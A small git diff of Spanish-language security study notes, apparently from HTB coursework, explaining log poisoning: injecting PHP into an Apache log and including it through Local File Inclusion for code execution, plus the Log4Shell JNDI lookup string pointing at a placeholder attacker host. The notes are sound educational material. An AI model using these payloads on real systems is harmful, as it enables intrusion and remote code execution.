@@ -41,7 +41,7 @@ Esto inserta una entrada que aparenta que **el admin** intentó un SQLi. <mark s
 message=<?php+echo+'pwned';+?>
 ```
 
-…y después incluir el fichero de log vía un **[[01 - Local File Inclusion (LFI)|Local File Inclusion]]** (`/vuln.php?file=/var/log/apache2/access.log`), que ejecuta el PHP inyectado. Es una de las cadenas LFI→RCE más usadas — detallada en [[07 - Log Poisoning y envenenamiento de sesiones|Log Poisoning]] del módulo de File Inclusion; en real habrá filtros que bypasear.
+…y después incluir el fichero de log vía un **[[01 - Local File Inclusion (LFI)|Local File Inclusion]]** (`/vuln.php?file=/var/log/apache2/access.log`), que ejecuta el PHP inyectado. Es una de las cadenas LFI→RCE más usadas — detallada en [[09 - Log Poisoning y envenenamiento de sesiones|Log Poisoning]] del módulo de File Inclusion; en real habrá filtros que bypasear.
 
 > [!important] Log4Shell: el ápice moderno de "datos no confiables en logs"
 > HTB no lo menciona, pero el caso más devastador de inyección en logs es **Log4Shell** (`CVE-2021-44228`, 2021). No es CRLF: Log4j **interpolaba** cadenas `${jndi:ldap://attacker/x}` presentes en **cualquier dato logueado** (un `User-Agent`, un campo de formulario) y hacía una petición JNDI que cargaba y ejecutaba código remoto. Afectó a medio Internet. La lección transversal: <mark style="background: #8000E1A6;">registrar datos controlados por el usuario es peligroso si el sistema de logs los **interpreta**</mark>, sea PHP incluido por LFI, JNDI en Log4j, o lo siguiente.
